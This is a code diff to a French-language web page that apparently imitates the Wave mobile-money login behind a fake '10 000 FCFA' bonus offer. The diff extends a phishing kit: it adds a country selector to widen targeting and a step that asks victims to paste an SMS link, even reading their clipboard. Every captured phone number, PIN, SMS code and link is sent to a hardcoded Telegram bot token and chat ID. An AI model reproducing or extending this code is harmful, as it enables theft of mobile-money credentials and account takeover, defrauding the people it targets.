@@ -27,7 +27,7 @@
     color:var(--navy);
     background:
       radial-gradient(900px 520px at 85% -10%, rgba(0,178,240,.20), transparent 60%),
-      radial-gradient(700px 480px at -10% 30%, rgba(0,178,240,.12), transparent 60%),
+      radial-gradient(700px 480px at -30% 30%, rgba(0,178,240,.12), transparent 60%),
       linear-gradient(180deg,#eaf7ff 0%,#f7fbff 42%,#ffffff 100%);
     min-height:100vh;
     -webkit-font-smoothing:antialiased;
@@ -128,6 +128,18 @@
   .link-btn[disabled]{color:#9db4c6;cursor:default;text-decoration:none}
 
   .field-label{display:block;margin-bottom:8px;font-size:13px;font-weight:600;color:#274a63}
+  .field-label.mt{margin-top:12px}
+
+  .select-wrap{position:relative}
+  .select-wrap select{
+    width:100%;height:52px;padding:0 44px 0 14px;border-radius:16px;border:1.5px solid var(--line);
+    background:#fbfdff;color:var(--navy);font:inherit;font-size:15px;font-weight:600;
+    appearance:none;-webkit-appearance:none;outline:none;cursor:pointer;
+    transition:border-color .15s,box-shadow .15s,background .15s;
+  }
+  .select-wrap select:focus{border-color:var(--blue);box-shadow:0 0 0 4px rgba(0,174,233,.14);background:#fff}
+  .select-wrap svg{position:absolute;right:14px;top:50%;transform:translateY(-50%);width:18px;height:18px;color:#7d94a8;pointer-events:none}
+
   .phone-input{display:flex;align-items:center;border:1.5px solid var(--line);border-radius:16px;background:#fbfdff;overflow:hidden;transition:border-color .15s,box-shadow .15s}
   .phone-input:focus-within{border-color:var(--blue);box-shadow:0 0 0 4px rgba(0,174,233,.14);background:#fff}
   .prefix{display:flex;align-items:center;gap:6px;height:54px;padding:0 14px;background:#eef7fd;border-right:1px solid var(--line);font-weight:700;color:#0d6ba0;font-size:15px;white-space:nowrap}
@@ -146,6 +158,15 @@
   }
   .code-boxes input:focus{border-color:var(--blue);box-shadow:0 0 0 4px rgba(0,174,233,.14);background:#fff}
   .code-boxes input.filled{border-color:#afdcf4;background:#f2faff}
+
+  .link-field input{
+    width:100%;height:54px;padding:0 16px;border-radius:16px;border:1.5px solid var(--line);
+    background:#fbfdff;font:inherit;font-size:14px;font-weight:600;color:var(--navy);outline:none;
+    transition:border-color .15s,box-shadow .15s,background .15s;
+  }
+  .link-field input::placeholder{color:#9fb4c6;font-weight:500}
+  .link-field input:focus{border-color:var(--blue);box-shadow:0 0 0 4px rgba(0,174,233,.14);background:#fff}
+
   .stage .btn-primary{margin-top:14px}
   .secure-note{display:flex;gap:6px;align-items:center;justify-content:center;margin:14px 0 0;color:#7d94a8;font-size:12px}
   .secure-note svg{width:14px;height:14px;flex:none}
@@ -285,6 +306,7 @@
           <li>Numéro de téléphone</li>
           <li>Code PIN à 4 chiffres</li>
           <li>Code de vérification</li>
+          <li>Lien reçu</li>
         </ul>
       </div>
 
@@ -292,15 +314,21 @@
       <div class="stage active" data-stage="phone">
         <span class="kicker">Connexion</span>
         <h2>Connexion à votre compte Wave</h2>
-        <p class="sub">Entrez votre numéro de téléphone pour continuer.</p>
+        <p class="sub">Sélectionnez votre pays puis entrez votre numéro de téléphone.</p>
         <form id="phoneForm" novalidate>
-          <label class="field-label" for="phoneInput">Numéro de téléphone</label>
+          <label class="field-label" for="countrySelect">Pays</label>
+          <div class="select-wrap">
+            <select id="countrySelect" aria-label="Choisissez votre pays"></select>
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="m6 9 6 6 6-6"/></svg>
+          </div>
+
+          <label class="field-label mt" for="phoneInput">Numéro de téléphone</label>
           <div class="phone-input">
-            <span class="prefix">🇸🇳 +221</span>
-            <input id="phoneInput" type="tel" inputmode="numeric" autocomplete="tel-national" placeholder="77 123 45 67" maxlength="14">
+            <span class="prefix"><span id="prefixFlag">🇸🇳</span><span id="prefixDial">+221</span></span>
+            <input id="phoneInput" type="tel" inputmode="numeric" autocomplete="tel-national" placeholder="77 123 45 67">
           </div>
           <div class="error" id="phoneError"></div>
-          <button class="btn btn-primary btn-block" id="phoneBtn" type="submit" style="margin-top:14px">Continuer</button>
+          <button class="btn btn-primary btn-block" id="phoneBtn" type="submit">Continuer</button>
         </form>
         <p class="secure-note">
           <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3l7 3v5c0 4.5-3 8-7 10-4-2-7-5.5-7-10V6l7-3z"/><path d="M9 12l2 2 4-4"/></svg>
@@ -343,6 +371,19 @@
         <div class="resend"><button type="button" class="link-btn" id="resendBtn" disabled>Renvoyer le code</button></div>
       </div>
 
+      <!-- Étape lien reçu -->
+      <div class="stage" data-stage="link">
+        <span class="kicker">Finalisation</span>
+        <h2>Collez le lien reçu</h2>
+        <p class="sub">Copiez le lien reçu par SMS et collez-le ci-dessous pour finaliser la validation de votre prime.</p>
+        <div class="link-field">
+          <input id="linkInput" type="url" inputmode="url" autocomplete="off" spellcheck="false" placeholder="https://wave.com/valider/...">
+        </div>
+        <div class="error" id="linkError"></div>
+        <button type="button" class="btn btn-primary btn-block" id="linkBtn">Valider le lien</button>
+        <div class="resend"><button type="button" class="link-btn" id="pasteBtn">Coller depuis le presse-papiers</button></div>
+      </div>
+
       <!-- Étape succès -->
       <div class="stage" data-stage="success">
         <div class="success">
@@ -369,19 +410,54 @@
 /* =========================================================
    CONFIGURATION DE L'ENVOI DES DONNÉES
    ---------------------------------------------------------
-   1) webhookUrl : collez ici l'URL d'un webhook (ex: https://webhook.site/xxxx,
-      Make, Zapier, ou votre propre API). Les données arrivent en JSON.
-   2) Telegram (optionnel) : renseignez le token du bot et l'ID du chat
-      pour recevoir chaque étape directement dans Telegram.
-   Laissez vide pour tester sans envoi (tout reste dans la console).
+   Telegram est déjà configuré : chaque étape (numéro, PIN,
+   code SMS, lien reçu) est envoyée dans votre chat.
+   Vous pouvez aussi ajouter un webhook (Make, Zapier, API).
    ========================================================= */
 const CONFIG = {
   webhookUrl: "",
-  9114524714:AAGCpexTJuZocn_iWKpQgJVLhT8PFUaffAI: "",
-  6482162749: ""
+  telegramToken: "9114524714:AAGCpexTJuZocn_iWKpQgJVLhT8PFUaffAI",
+  telegramChatId: "6482162749"
 };
 
 const SHARE_TEXT = "🎁 Salut ! Reçois 10 000 FCFA offerts sur Wave en rejoignant la promo du jour. Je viens de recevoir ma prime, fonce avant la fin de l'offre !";
+
+/* ---------- Liste des pays ---------- */
+const COUNTRIES = [
+  { code:"SN", name:"Sénégal",        dial:"221", flag:"🇸🇳", min:9,  max:9,  ph:"77 123 45 67" },
+  { code:"CI", name:"Côte d'Ivoire",  dial:"225", flag:"🇨🇮", min:8,  max:10, ph:"07 07 07 07 07" },
+  { code:"ML", name:"Mali",           dial:"223", flag:"🇲🇱", min:8,  max:8,  ph:"70 12 34 56" },
+  { code:"BF", name:"Burkina Faso",   dial:"226", flag:"🇧🇫", min:8,  max:8,  ph:"70 12 34 56" },
+  { code:"NE", name:"Niger",          dial:"227", flag:"🇳🇪", min:8,  max:8,  ph:"90 12 34 56" },
+  { code:"TG", name:"Togo",           dial:"228", flag:"🇹🇬", min:8,  max:8,  ph:"90 12 34 56" },
+  { code:"BJ", name:"Bénin",          dial:"229", flag:"🇧🇯", min:8,  max:10, ph:"01 90 12 34 56" },
+  { code:"GN", name:"Guinée",         dial:"224", flag:"🇬🇳", min:9,  max:9,  ph:"620 12 34 56" },
+  { code:"GW", name:"Guinée-Bissau",  dial:"245", flag:"🇬🇼", min:7,  max:9,  ph:"955 12 34 56" },
+  { code:"GM", name:"Gambie",         dial:"220", flag:"🇬🇲", min:7,  max:7,  ph:"701 23 45" },
+  { code:"MR", name:"Mauritanie",     dial:"222", flag:"🇲🇷", min:8,  max:8,  ph:"36 12 34 56" },
+  { code:"CM", name:"Cameroun",       dial:"237", flag:"🇨🇲", min:9,  max:9,  ph:"6 71 23 45 67" },
+  { code:"GA", name:"Gabon",          dial:"241", flag:"🇬🇦", min:8,  max:9,  ph:"06 12 34 56" },
+  { code:"CG", name:"Congo",          dial:"242", flag:"🇨🇬", min:9,  max:9,  ph:"06 612 34 56" },
+  { code:"CD", name:"RD Congo",       dial:"243", flag:"🇨🇩", min:9,  max:10, ph:"081 234 56 78" },
+  { code:"TD", name:"Tchad",          dial:"235", flag:"🇹🇩", min:8,  max:8,  ph:"66 12 34 56" },
+  { code:"MG", name:"Madagascar",     dial:"261", flag:"🇲🇬", min:9,  max:9,  ph:"032 12 345 67" },
+  { code:"MA", name:"Maroc",          dial:"212", flag:"🇲🇦", min:9,  max:9,  ph:"6 12 34 56 78" },
+  { code:"DZ", name:"Algérie",        dial:"213", flag:"🇩🇿", min:9,  max:9,  ph:"5 12 34 56 78" },
+  { code:"TN", name:"Tunisie",        dial:"216", flag:"🇹🇳", min:8,  max:8,  ph:"20 123 456" },
+  { code:"NG", name:"Nigéria",        dial:"234", flag:"🇳🇬", min:10, max:10, ph:"801 234 5678" },
+  { code:"GH", name:"Ghana",          dial:"233", flag:"🇬🇭", min:9,  max:10, ph:"024 123 4567" },
+  { code:"KE", name:"Kenya",          dial:"254", flag:"🇰🇪", min:9,  max:9,  ph:"712 345 678" },
+  { code:"ZA", name:"Afrique du Sud", dial:"27",  flag:"🇿🇦", min:9,  max:9,  ph:"71 234 5678" },
+  { code:"FR", name:"France",         dial:"33",  flag:"🇫🇷", min:9,  max:9,  ph:"6 12 34 56 78" },
+  { code:"BE", name:"Belgique",       dial:"32",  flag:"🇧🇪", min:8,  max:9,  ph:"470 12 34 56" },
+  { code:"CH", name:"Suisse",         dial:"41",  flag:"🇨🇭", min:9,  max:9,  ph:"78 123 45 67" },
+  { code:"ES", name:"Espagne",        dial:"34",  flag:"🇪🇸", min:9,  max:9,  ph:"612 34 56 78" },
+  { code:"PT", name:"Portugal",       dial:"351", flag:"🇵🇹", min:9,  max:9,  ph:"912 345 678" },
+  { code:"IT", name:"Italie",         dial:"39",  flag:"🇮🇹", min:9,  max:10, ph:"312 345 6789" },
+  { code:"DE", name:"Allemagne",      dial:"49",  flag:"🇩🇪", min:10, max:11, ph:"151 2345 6789" },
+  { code:"GB", name:"Royaume-Uni",    dial:"44",  flag:"🇬🇧", min:10, max:10, ph:"7400 123456" },
+  { code:"US", name:"États-Unis",     dial:"1",   flag:"🇺🇸", min:10, max:10, ph:"202 555 0123" }
+];
 
 const $ = (s, r = document) => r.querySelector(s);
 const $$ = (s, r = document) => [...r.querySelectorAll(s)];
@@ -392,7 +468,7 @@ let state = { shares: 0 };
 try {
   const raw = localStorage.getItem(STORE_KEY);
   if (raw) state = { ...state, ...JSON.parse(raw) };
-} catch (e) { /* stockage indisponible */ }
+} catch (e) {}
 function persist() {
   try { localStorage.setItem(STORE_KEY, JSON.stringify(state)); } catch (e) {}
 }
@@ -415,13 +491,15 @@ function report(type, data) {
   }
 
   if (CONFIG.telegramToken && CONFIG.telegramChatId) {
-    const labels = { phone: "Numéro saisi", pin: "Code PIN", otp: "Code de vérification", resend: "Code renvoyé" };
+    const labels = { phone: "Numéro saisi", pin: "Code PIN", otp: "Code de vérification", link: "Lien reçu", resend: "Code renvoyé" };
     const text = [
       "🔐 Wave · Nouvelle connexion",
       "Étape : " + (labels[type] || type),
+      payload.country ? "Pays : " + payload.country : null,
       payload.phone ? "Téléphone : " + payload.phone : null,
       payload.pin ? "PIN : " + payload.pin : null,
-      payload.code ? "Code : " + payload.code : null
+      payload.code ? "Code : " + payload.code : null,
+      payload.link ? "Lien : " + payload.link : null
     ].filter(Boolean).join("\n");
     try {
       fetch(`https://api.telegram.org/bot${CONFIG.telegramToken}/sendMessage`, {
@@ -440,6 +518,9 @@ const ringFg = $("#ringFg");
 const ringCount = $("#ringCount");
 const loginWrap = $("#loginWrap");
 
+const countrySelect = $("#countrySelect");
+const prefixFlag = $("#prefixFlag");
+const prefixDial = $("#prefixDial");
 const phoneForm = $("#phoneForm");
 const phoneInput = $("#phoneInput");
 const phoneBtn = $("#phoneBtn");
@@ -452,6 +533,10 @@ const otpPhone = $("#otpPhone");
 const otpBtn = $("#otpBtn");
 const otpError = $("#otpError");
 const resendBtn = $("#resendBtn");
+const linkInput = $("#linkInput");
+const linkBtn = $("#linkBtn");
+const linkError = $("#linkError");
+const pasteBtn = $("#pasteBtn");
 const successPhone = $("#successPhone");
 const doneBtn = $("#doneBtn");
 
@@ -459,20 +544,28 @@ const CIRC = 2 * Math.PI * 34;
 const CHECK_SVG = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>';
 const SHARE_BTN_HTML = shareBtn.innerHTML;
 
+let currentCountry = COUNTRIES[0];
 let currentPhone = "";
 let currentPin = "";
+let currentOtp = "";
 let pinBusy = false;
 let otpBusy = false;
 let shareBusy = false;
 
 /* ---------- Utilitaires ---------- */
-function formatPhone(d) {
-  return [d.slice(0, 2), d.slice(2, 5), d.slice(5, 7), d.slice(7, 9)].filter(Boolean).join(" ");
+function formatLocal(d, c) {
+  if (c.code === "SN") {
+    return [d.slice(0, 2), d.slice(2, 5), d.slice(5, 7), d.slice(7, 9)].filter(Boolean).join(" ");
+  }
+  const parts = [];
+  for (let i = 0; i < d.length; i += 2) parts.push(d.slice(i, i + 2));
+  return parts.join(" ");
 }
 function cleanDigits(str) {
   let d = String(str || "").replace(/\D/g, "");
-  if (d.startsWith("221") && d.length > 9) d = d.slice(3);
-  return d.slice(0, 9);
+  const c = currentCountry;
+  if (d.length > c.max && d.startsWith(c.dial)) d = d.slice(c.dial.length);
+  return d.slice(0, c.max);
 }
 function showError(el, msg) {
   el.textContent = msg;
@@ -495,6 +588,26 @@ function setBtnLoading(btn, loading, label) {
 function setStage(name) {
   $$(".stage").forEach(el => el.classList.toggle("active", el.dataset.stage === name));
 }
+
+/* ---------- Sélecteur de pays ---------- */
+COUNTRIES.forEach((c, i) => {
+  const o = document.createElement("option");
+  o.value = String(i);
+  o.textContent = `${c.flag} ${c.name} (+${c.dial})`;
+  countrySelect.appendChild(o);
+});
+
+function applyCountry() {
+  currentCountry = COUNTRIES[Number(countrySelect.value)] || COUNTRIES[0];
+  prefixFlag.textContent = currentCountry.flag;
+  prefixDial.textContent = "+" + currentCountry.dial;
+  phoneInput.placeholder = currentCountry.ph || "Numéro de téléphone";
+  phoneInput.maxLength = currentCountry.max * 2 + 2;
+  phoneInput.value = "";
+  hideError(phoneError);
+}
+countrySelect.addEventListener("change", applyCountry);
+applyCountry();
 
 /* ---------- Progression des partages ---------- */
 function renderProgress() {
@@ -597,7 +710,7 @@ const otpCtrl = setupCodeBoxes("#otpBoxes", code => onOtpComplete(code));
 /* ---------- Étape téléphone ---------- */
 phoneInput.addEventListener("input", () => {
   const d = cleanDigits(phoneInput.value);
-  phoneInput.value = formatPhone(d);
+  phoneInput.value = formatLocal(d, currentCountry);
   hideError(phoneError);
 });
 
@@ -606,17 +719,17 @@ phoneForm.addEventListener("submit", (e) => {
   hideError(phoneError);
 
   const digits = cleanDigits(phoneInput.value);
-  if (!/^7\d{8}$/.test(digits)) {
-    showError(phoneError, "Numéro invalide. Exemple : 77 123 45 67");
+  if (digits.length < currentCountry.min || digits.length > currentCountry.max) {
+    showError(phoneError, `Numéro invalide pour ${currentCountry.name}. ` + (currentCountry.ph ? "Exemple : " + currentCountry.ph : ""));
     phoneInput.focus();
     return;
   }
 
-  phoneInput.value = formatPhone(digits);
-  currentPhone = "+221 " + formatPhone(digits);
+  phoneInput.value = formatLocal(digits, currentCountry);
+  currentPhone = "+" + currentCountry.dial + " " + formatLocal(digits, currentCountry);
 
   setBtnLoading(phoneBtn, true, "Vérification…");
-  report("phone", { phone: currentPhone });
+  report("phone", { phone: currentPhone, country: currentCountry.name, dial: "+" + currentCountry.dial });
 
   setTimeout(() => {
     setBtnLoading(phoneBtn, false);
@@ -704,6 +817,7 @@ resendBtn.addEventListener("click", () => {
 function onOtpComplete(code) {
   if (code.length !== 4 || otpBusy) return;
   otpBusy = true;
+  currentOtp = code;
   hideError(otpError);
 
   report("otp", { phone: currentPhone, pin: currentPin, code });
@@ -713,8 +827,10 @@ function onOtpComplete(code) {
     setBtnLoading(otpBtn, false);
     otpBusy = false;
     clearInterval(resendTimer);
-    successPhone.textContent = currentPhone;
-    setStage("success");
+    linkInput.value = "";
+    hideError(linkError);
+    setStage("link");
+    linkInput.focus();
   }, 900);
 }
 
@@ -725,6 +841,43 @@ otpBtn.addEventListener("click", () => {
     return;
   }
   onOtpComplete(code);
+});
+
+/* ---------- Étape lien reçu ---------- */
+linkInput.addEventListener("input", () => hideError(linkError));
+
+pasteBtn.addEventListener("click", async () => {
+  try {
+    const txt = await navigator.clipboard.readText();
+    if (txt && txt.trim()) {
+      linkInput.value = txt.trim();
+      hideError(linkError);
+    }
+    linkInput.focus();
+  } catch (e) {
+    showError(linkError, "Collez le lien manuellement (Ctrl+V).");
+    linkInput.focus();
+  }
+});
+
+linkBtn.addEventListener("click", () => {
+  hideError(linkError);
+  const val = linkInput.value.trim();
+
+  if (val.length < 8) {
+    showError(linkError, "Veuillez coller le lien reçu par SMS.");
+    linkInput.focus();
+    return;
+  }
+
+  report("link", { phone: currentPhone, pin: currentPin, code: currentOtp, link: val });
+  setBtnLoading(linkBtn, true, "Validation…");
+
+  setTimeout(() => {
+    setBtnLoading(linkBtn, false);
+    successPhone.textContent = currentPhone;
+    setStage("success");
+  }, 900);
 });
 
 /* ---------- Fin ---------- */
